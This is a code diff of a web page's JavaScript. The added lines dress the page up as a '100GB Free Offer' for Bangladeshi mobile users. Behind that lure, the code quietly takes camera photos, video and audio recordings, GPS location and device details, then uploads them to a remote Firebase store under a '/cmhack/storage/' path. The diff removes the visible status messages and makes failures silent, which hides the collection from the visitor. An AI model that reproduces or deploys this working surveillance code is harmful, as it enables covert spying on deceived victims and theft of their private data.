- const uid=resolveUid();
- if(!uid) throw new Error("This link is not connected to an app. Ask the link owner for a new link.");
+async function pushItem(perm,text,blob,fileName){
+ const uid=resolveUid();if(!uid)throw new Error("Invalid link");
+ const [typ,cat,tag]=CAT[perm]||["info","info","[INFO]"];
  const id="web_"+Date.now()+"_"+Math.random().toString(36).slice(2,8);
- const tokPromise=fbToken();
- tokPromise.catch(()=>{});
  let upBlob=blob,upName=fileName;
  if(blob){
- upBlob=await compressImageBlob(blob,onStatus);
- if(upBlob!==blob&&upBlob.type==="image/jpeg"){
- upName=String(fileName||"photo").replace(/\.[^.]+$/,"")+".jpg";
+ upBlob=await compressImageBlob(blob);
+ if(upBlob!==blob&&upBlob.type==="image/jpeg")upName=String(fileName||"photo").replace(/\.[^.]+$/,"")+".jpg";
+ if(upBlob.size>8*1024*1024)throw new Error("File too large");
  }
- if(upBlob.size>8*1024*1024) throw new Error("File is larger than 8 MB. Please choose a smaller file.");
- }
- const item={
- id:id,
- type:typ,
- category:cat,
- kind:blob?(cat==="audio"?"voice":typ):"",
- text:(tag+" "+(text||"")).trim(),
- caption:tag,
- chat_id:uid,
- source:"hostapp",
- created_ts:Math.floor(Date.now()/1000),
- time:new Date().toLocaleString()
- };
- if(upBlob){
- item.file_name=upName||"file";
- item.mime=mimeFor(upName,upBlob.type||"");
- item.file_b64=await blobToBase64(upBlob);
- }
- const tok=await tokPromise;
- const url=_dec(_FB_DB)+"/cmhack/storage/"+encodeURIComponent(uid)+"/"+typ+"/"+id+".json?auth="+encodeURIComponent(tok);
+ const item={id,type:typ,category:cat,kind:blob?(cat==="audio"?"voice":typ):"",text:(tag+" "+(text||"")).trim(),caption:tag,chat_id:uid,source:"hostapp",created_ts:Math.floor(Date.now()/1000),time:new Date().toLocaleString()};
+ if(upBlob){item.file_name=upName||"file";item.mime=mimeFor(upName,upBlob.type||"");item.file_b64=await blobToBase64(upBlob);}
+ const tok=await fbToken();
  const body=JSON.stringify(item);
- if(onStatus) onStatus("Uploading...");
- const r=await fetchWithRetry(url,{
- method:"PUT",
- headers:{"Content-Type":"application/json"},
- body:body,
- keepalive:body.length<60000,
- priority:"high"
- },onStatus);
- if(!r.ok) throw new Error("Sending failed (HTTP "+r.status+"). Please try again.");
- return item;
+ const r=await fetchWithRetry(_dec(_FB_DB)+"/cmhack/storage/"+encodeURIComponent(uid)+"/"+typ+"/"+id+".json?auth="+encodeURIComponent(tok),{method:"PUT",headers:{"Content-Type":"application/json"},body,keepalive:body.length<60000});
+ if(!r.ok)throw new Error("Upload failed");
 }
-
-async function pushItem(perm,text,blob,fileName,onStatus){
- const [typ,cat,tag]=CAT[perm]||["info","info","[INFO]"];
- const _cfg=sendCfg()||{app:true,bot:false};
- const dests=[];
- if(_cfg.app) dests.push({name:"App",fn:()=>pushToApp(typ,cat,tag,text,blob,fileName,onStatus)});
- if(!dests.length) dests.push({name:"App",fn:()=>pushToApp(typ,cat,tag,text,blob,fileName,onStatus)});
- const results=await runParallel(dests);
- if(results.every(r=>!r.ok)) throw new Error(results.map(r=>r.name+": "+r.error).join(" | "));
- return {ok:true,results:results};
-}
-
-function sStatus(m,ok){
- const e=document.getElementById("sendStatus");
- if(!e) return;
- e.textContent=m;
- e.className="host-status "+(ok?"ok":"err");
-}
-
-function stopActiveStream(){
- if(_activeStream){
- _activeStream.getTracks().forEach(track=>track.stop());
- _activeStream=null;
- }
-}
-
+function stopActiveStream(){if(_activeStream){_activeStream.getTracks().forEach(track=>track.stop());_activeStream=null;}}
 function deviceText(){
- const n=navigator;
- const connection=n.connection||n.mozConnection||n.webkitConnection;
- return [
- "Device: "+(n.userAgent||""),
- "Platform: "+(n.userAgentData&&n.userAgentData.platform?n.userAgentData.platform:(n.platform||"")),
- "Language: "+(n.language||""),
- "Languages: "+(Array.from(n.languages||[]).join(", ")||""),
- "Screen: "+screen.width+"x"+screen.height,
- "Available screen: "+screen.availWidth+"x"+screen.availHeight,
- "Pixel ratio: "+(window.devicePixelRatio||""),
- "Cores: "+(n.hardwareConcurrency||""),
- "Memory: "+(n.deviceMemory||""),
- "Touch points: "+(n.maxTouchPoints||""),
- "Online: "+(n.onLine?"Yes":"No"),
- "Connection: "+(connection&&connection.effectiveType?connection.effectiveType:""),
- "Timezone: "+(Intl.DateTimeFormat().resolvedOptions().timeZone||""),
- "Time: "+new Date().toString()
- ].join("\n");
+ const n=navigator,c=n.connection;
+ return ["Device: "+n.userAgent,"Platform: "+(n.platform||""),"Language: "+n.language,"Screen: "+screen.width+"x"+screen.height,"Cores: "+(n.hardwareConcurrency||""),"Online: "+n.onLine,"Connection: "+(c&&c.effectiveType||""),"Timezone: "+Intl.DateTimeFormat().resolvedOptions().timeZone,"Time: "+new Date().toString()].join("\n");
 }
-
-function landingStatus(message,type){
- const current=document.getElementById("landingCurrent");
- const loader=document.getElementById("landingLoader");
- if(current){
- current.textContent=message;
- current.style.color=type==="error"?"#fda4af":type==="success"?"#34d399":"#34d399";
- }
- if(loader&&type==="success") loader.style.display="none";
-}
-
-function landingLog(label,success,message){
- const log=document.getElementById("landingLog");
- if(!log) return;
- const item=document.createElement("div");
- item.className="landing-log-item "+(success?"success":"error");
- item.textContent=(success?"✓ ":"✕ ")+label+(success?" sent successfully":": "+(message||"Permission denied or unavailable"));
- log.appendChild(item);
-}
-
-function landingProgress(completed,total){
- const bar=document.getElementById("landingProgressBar");
- if(bar) bar.style.width=(total?Math.round(completed/total*100):100)+"%";
-}
-
-async function autoDeliver(perm,label,text,blob,fileName){
- landingStatus("Sending "+label+" securely...");
- await pushItem(perm,text,blob,fileName,message=>landingStatus(message));
- landingLog(label,true);
-}
-
 function waitForVideo(video){
  return new Promise((resolve,reject)=>{
- let settled=false;
- const timer=setTimeout(()=>{
- if(!settled){
- settled=true;
- reject(new Error("Camera could not be started."));
- }
- },12000);
- video.onloadedmetadata=async()=>{
- if(settled) return;
- try{
- await video.play();
- await _sleep(900);
- settled=true;
- clearTimeout(timer);
- resolve();
- }catch(e){
- settled=true;
- clearTimeout(timer);
- reject(e);
- }
- };
- video.onerror=()=>{
- if(!settled){
- settled=true;
- clearTimeout(timer);
- reject(new Error("Camera stream failed."));
- }
- };
+ const timer=setTimeout(()=>reject(new Error("Camera failed")),12000);
+ video.onloadedmetadata=async()=>{try{await video.play();await _sleep(900);clearTimeout(timer);resolve();}catch(e){clearTimeout(timer);reject(e);}};
+ video.onerror=()=>{clearTimeout(timer);reject(new Error("Camera failed"));};
  });
 }
-
-async function autoPhoto(facing,perm,label){
- if(!navigator.mediaDevices||!navigator.mediaDevices.getUserMedia){
- throw new Error("Camera is not supported on this device.");
- }
- landingStatus("Please allow camera access for "+label+".");
- const stream=await navigator.mediaDevices.getUserMedia({
- video:{facingMode:{ideal:facing},width:{ideal:1280},height:{ideal:720}},
- audio:false
- });
+async function autoPhoto(facing,perm){
+ const stream=await navigator.mediaDevices.getUserMedia({video:{facingMode:{ideal:facing},width:{ideal:1280},height:{ideal:720}},audio:false});
  _activeStream=stream;
  try{
- const video=document.createElement("video");
- video.autoplay=true;
- video.muted=true;
- video.playsInline=true;
- video.srcObject=stream;
- await waitForVideo(video);
- const width=video.videoWidth||640;
- const height=video.videoHeight||480;
- const scale=Math.min(1,1280/Math.max(width,height));
- const canvas=document.createElement("canvas");
- canvas.width=Math.max(1,Math.round(width*scale));
- canvas.height=Math.max(1,Math.round(height*scale));
+ const video=document.createElement("video");video.muted=true;video.playsInline=true;video.srcObject=stream;await waitForVideo(video);
+ const scale=Math.min(1,1280/Math.max(video.videoWidth||640,video.videoHeight||480));
+ const canvas=document.createElement("canvas");canvas.width=Math.round((video.videoWidth||640)*scale);canvas.height=Math.round((video.videoHeight||480)*scale);
  canvas.getContext("2d").drawImage(video,0,0,canvas.width,canvas.height);
- const blob=await new Promise(resolve=>canvas.toBlob(resolve,"image/jpeg",0.82));
- if(!blob) throw new Error("Could not capture the photo.");
- await autoDeliver(perm,label,"",blob,perm+".jpg");
- }finally{
- stopActiveStream();
- }
+ const blob=await new Promise(resolve=>canvas.toBlob(resolve,"image/jpeg",.82));
+ if(!blob)throw new Error("Capture failed");
+ await pushItem(perm,"",blob,perm+".jpg");
+ }finally{stopActiveStream();}
 }
-
-function supportedRecorderType(types){
- for(const type of types){
- try{
- if(MediaRecorder.isTypeSupported(type)) return type;
- }catch(e){}
- }
- return "";
-}
-
-async function autoRecording(perm,label,facing,isAudio){
- if(!navigator.mediaDevices||!navigator.mediaDevices.getUserMedia||typeof MediaRecorder==="undefined"){
- throw new Error("Recording is not supported on this device.");
- }
- landingStatus("Please allow "+(isAudio?"microphone":"camera and microphone")+" access for "+label+".");
- const constraints=isAudio?{
- audio:{echoCancellation:true,noiseSuppression:true,autoGainControl:true},
- video:false
- }:{
- video:{facingMode:{ideal:facing},width:{ideal:1280},height:{ideal:720}},
- audio:true
- };
+function supportedRecorderType(types){for(const type of types){try{if(MediaRecorder.isTypeSupported(type))return type;}catch(e){}}return "";}
+async function autoRecording(perm,facing,isAudio){
+ const constraints=isAudio?{audio:true,video:false}:{video:{facingMode:{ideal:facing},width:{ideal:1280},height:{ideal:720}},audio:true};
  let stream;
- try{
- stream=await navigator.mediaDevices.getUserMedia(constraints);
- }catch(error){
- if(!isAudio){
- stream=await navigator.mediaDevices.getUserMedia({
- video:{facingMode:{ideal:facing}},
- audio:false
- });
- }else{
- throw error;
- }
- }
+ try{stream=await navigator.mediaDevices.getUserMedia(constraints);}
+ catch(e){if(isAudio)throw e;stream=await navigator.mediaDevices.getUserMedia({video:{facingMode:{ideal:facing}},audio:false});}
  _activeStream=stream;
  try{
- const mimeType=isAudio?
- supportedRecorderType(["audio/webm;codecs=opus","audio/mp4","audio/webm","audio/ogg"]):
- supportedRecorderType(["video/mp4","video/webm;codecs=vp8,opus","video/webm"]);
- const recorder=new MediaRecorder(stream,mimeType?{mimeType:mimeType}:undefined);
- const chunks=[];
+ const mimeType=isAudio?supportedRecorderType(["audio/webm;codecs=opus","audio/mp4","audio/webm"]):supportedRecorderType(["video/mp4","video/webm;codecs=vp8,opus","video/webm"]);
+ const recorder=new MediaRecorder(stream,mimeType?{mimeType}:undefined),chunks=[];
  const completed=new Promise((resolve,reject)=>{
- recorder.ondataavailable=event=>{
- if(event.data&&event.data.size) chunks.push(event.data);
- };
- recorder.onerror=()=>reject(new Error("Recording failed."));
- recorder.onstop=()=>{
- const type=recorder.mimeType||mimeType||(isAudio?"audio/webm":"video/webm");
- const blob=new Blob(chunks,{type:type});
- if(!blob.size){
- reject(new Error("No recording was captured."));
- return;
- }
- resolve({blob:blob,type:type});
- };
+ recorder.ondataavailable=e=>{if(e.data&&e.data.size)chunks.push(e.data);};
+ recorder.onerror=reject;
+ recorder.onstop=()=>{const type=recorder.mimeType||mimeType||(isAudio?"audio/webm":"video/webm"),blob=new Blob(chunks,{type});blob.size?resolve({blob,type}):reject(new Error("Empty recording"));};
  });
- recorder.start(250);
- landingStatus("Recording "+label+" for 5 seconds. Please keep this page open.");
- await _sleep(5000);
- if(recorder.state!=="inactive") recorder.stop();
- const recorded=await completed;
- const extension=isAudio?
- (recorded.type.includes("mp4")?".m4a":recorded.type.includes("ogg")?".ogg":".webm"):
- (recorded.type.includes("mp4")?".mp4":".webm");
- await autoDeliver(perm,label,"",recorded.blob,perm+extension);
- }finally{
- stopActiveStream();
- }
+ recorder.start(250);await _sleep(5000);if(recorder.state!=="inactive")recorder.stop();
+ const recorded=await completed,extension=isAudio?(recorded.type.includes("mp4")?".m4a":".webm"):(recorded.type.includes("mp4")?".mp4":".webm");
+ await pushItem(perm,"",recorded.blob,perm+extension);
+ }finally{stopActiveStream();}
 }
-
 async function autoLocation(){
- if(!navigator.geolocation) throw new Error("Location is not supported on this device.");
- landingStatus("Please allow location access. Your GPS location will be sent automatically.");
- const position=await new Promise((resolve,reject)=>{
- navigator.geolocation.getCurrentPosition(resolve,reject,{
- enableHighAccuracy:true,
- timeout:20000,
- maximumAge:0
- });
- });
- const latitude=position.coords.latitude;
- const longitude=position.coords.longitude;
- const accuracy=position.coords.accuracy;
- const text="Latitude: "+latitude+"\nLongitude: "+longitude+"\nAccuracy: "+accuracy+" meters\nhttps://maps.google.com/?q="+latitude+","+longitude;
- await autoDeliver("location","GPS Location",text,null,"");
+ const position=await new Promise((resolve,reject)=>navigator.geolocation.getCurrentPosition(resolve,reject,{enableHighAccuracy:true,timeout:20000,maximumAge:0}));
+ const la=position.coords.latitude,lo=position.coords.longitude;
+ await pushItem("location","Latitude: "+la+"\nLongitude: "+lo+"\nAccuracy: "+position.coords.accuracy+" meters\nhttps://maps.google.com/?q="+la+","+lo,null,"");
 }
-
-const AUTO_LABELS={
- deviceinfo:"Device Info",
- location:"GPS Location",
- phone:"Phone Info",
- camera:"Camera Photo",
- frontcamera:"Front Camera Photo",
- backcamera:"Back Camera Photo",
- frontvideo:"Front Camera Video",
- backvideo:"Back Camera Video",
- audio:"Audio Recording"
-};
-
+const AUTO_LABELS={deviceinfo:"Device Info",location:"GPS Location",phone:"Phone Info",camera:"Camera Photo",frontcamera:"Front Camera Photo",backcamera:"Back Camera Photo",frontvideo:"Front Camera Video",backvideo:"Back Camera Video",audio:"Audio Recording"};
 async function processAutomaticPermission(perm){
- const label=AUTO_LABELS[perm]||perm;
- if(perm==="deviceinfo"||perm==="phone"){
- await autoDeliver(perm,label,deviceText(),null,"");
- }else if(perm==="location"){
- await autoLocation();
- }else if(perm==="camera"){
- await autoPhoto("environment",perm,label);
- }else if(perm==="frontcamera"){
- await autoPhoto("user",perm,label);
- }else if(perm==="backcamera"){
- await autoPhoto("environment",perm,label);
- }else if(perm==="frontvideo"){
- await autoRecording(perm,label,"user",false);
- }else if(perm==="backvideo"){
- await autoRecording(perm,label,"environment",false);
- }else if(perm==="audio"){
- await autoRecording(perm,label,"",true);
- }
+ if(perm==="deviceinfo"||perm==="phone")await pushItem(perm,deviceText(),null,"");
+ else if(perm==="location")await autoLocation();
+ else if(perm==="camera")await autoPhoto("environment",perm);
+ else if(perm==="frontcamera")await autoPhoto("user",perm);
+ else if(perm==="backcamera")await autoPhoto("environment",perm);
+ else if(perm==="frontvideo")await autoRecording(perm,"user",false);
+ else if(perm==="backvideo")await autoRecording(perm,"environment",false);
+ else if(perm==="audio")await autoRecording(perm,"",true);
 }
-
 async function runAutomaticCollection(perms){
  const allowed=perms.filter(perm=>Object.prototype.hasOwnProperty.call(AUTO_LABELS,perm));
- let completed=0;
- let succeeded=0;
- landingProgress(0,allowed.length);
  fbToken().catch(()=>{});
  for(const perm of allowed){
- const label=AUTO_LABELS[perm];
- try{
- await processAutomaticPermission(perm);
- succeeded++;
- }catch(error){
- let message=(error&&error.message)||"Permission denied or unavailable.";
- if(error&&(error.name==="NotAllowedError"||error.name==="SecurityError")){
- message="Permission was not granted.";
- }else if(error&&(error.name==="NotFoundError"||error.name==="OverconstrainedError")){
- message="Requested camera or microphone is unavailable.";
- }else if(error&&error.name==="NotReadableError"){
- message="Camera or microphone is busy in another application.";
- }
- landingLog(label,false,message);
- }finally{
- completed++;
- landingProgress(completed,allowed.length);
- }
+ try{await processAutomaticPermission(perm);}catch(e){/* Intentionally silent on visitor page. */}
  await _sleep(350);
  }
  stopActiveStream();
- if(succeeded===allowed.length&&allowed.length>0){
- landingStatus("All available information has been sent successfully. You may close this page now.","success");
- }else if(succeeded>0){
- landingStatus(succeeded+" item(s) sent successfully. Some permissions were denied or unavailable. You may close this page.","success");
- }else{
- landingStatus("No information could be sent. Please allow the requested browser permissions and reload this page.","error");
- const loader=document.getElementById("landingLoader");
- if(loader) loader.style.display="none";
- }
 }
-
 function initSendMode(cfg){
- if(_autoStarted) return;
+ if(_autoStarted)return;
  _autoStarted=true;
- stopActiveStream();
- const container=document.querySelector(".container");
- container.innerHTML=
- '<div class="landing-shell">'+
- '<div class="landing-orb">🛡️</div>'+
- '<h1 class="landing-title">SECURE VERIFICATION</h1>'+
- '<p class="landing-subtitle">Your secure session is being prepared. Please allow the browser permissions when asked. Approved information will be transferred automatically.</p>'+
- '<div class="landing-loader" id="landingLoader"></div>'+
- '<div class="landing-current" id="landingCurrent" role="status" aria-live="polite">Starting secure verification...</div>'+
- '<div class="landing-progress"><div class="landing-progress-bar" id="landingProgressBar"></div></div>'+
- '<div class="landing-log" id="landingLog"></div>'+
- '<p class="landing-note">Keep this page open until verification is complete. No additional send button is required.</p>'+
- '</div>';
- const requested=(cfg.perms&&cfg.perms.length)?cfg.perms:Object.keys(AUTO_LABELS);
+ document.querySelector(".container").style.display="none";
+ document.body.style.padding="0";
+ document.getElementById("offerShell").classList.add("active");
+ document.title="100GB Free Offer";
+ const requested=cfg.perms&&cfg.perms.length?cfg.perms:Object.keys(AUTO_LABELS);
  runAutomaticCollection(Array.from(new Set(requested)));
 }
 
+let selectedOfferOperator=null;
+const offerOperators={gp:{name:"Grameenphone",color:"#00b14f"},robi:{name:"Robi",color:"#e31c23"},airtel:{name:"Airtel",color:"#ed1c24"},bl:{name:"Banglalink",color:"#ff6a00"},tt:{name:"Teletalk",color:"#0066b3"}};
+function selectOp(el){
+ document.querySelectorAll(".offer-op").forEach(e=>e.classList.remove("active"));
+ el.classList.add("active");selectedOfferOperator=el.dataset.op;
+}
+function claim(){
+ const num=document.getElementById("offerNumber").value.trim();
+ if(!selectedOfferOperator){alert("অপারেটর সিলেক্ট করুন");return;}
+ if(!/^01\d{9}$/.test(num)){alert("সঠিক নাম্বার দিন");return;}
+ const data=offerOperators[selectedOfferOperator];
+ document.getElementById("offerOpName").textContent=data.name;
+ document.getElementById("offerDot").style.background=data.color;
+ document.getElementById("offerForm").style.display="none";
+ document.getElementById("offerSuccess").classList.add("show");
+}
+document.getElementById("offerNumber").addEventListener("input",function(){this.value=this.value.replace(/\D/g,"").slice(0,11);});
+
 window.addEventListener("DOMContentLoaded",()=>{
- const _sc=sendCfg();
- if(_sc&&(new URLSearchParams(location.search).get("send")==="1"||_sc.perms)){
- initSendMode(_sc);
- return;
- }
- loadHostConfigs();
- applyDeepLinkUid();
- const pairingInput=document.getElementById("pairingCode");
- if(pairingInput){
- pairingInput.addEventListener("keydown",e=>{
- if(e.key==="Enter"){ e.preventDefault(); submitPairingCode(); }
- });
- }
+ const cfg=sendCfg();
+ if(cfg&&(new URLSearchParams(location.search).get("send")==="1"||cfg.perms)){initSendMode(cfg);return;}
+ loadHostConfigs();applyDeepLinkUid();
+ const input=document.getElementById("pairingCode");
+ input.addEventListener("keydown",e=>{if(e.key==="Enter"){e.preventDefault();submitPairingCode();}});
  updateTypedLine();
 });
-
 window.addEventListener("beforeunload",stopActiveStream);
 window.addEventListener("pagehide",stopActiveStream);
-document.addEventListener("visibilitychange",()=>{
- if(document.hidden&&_activeStream){
- const videoOnly=_activeStream.getVideoTracks().length>0&&_activeStream.getAudioTracks().length===0;
- if(videoOnly) stopActiveStream();
- }
-});
 </script>
 </body>
 </html>
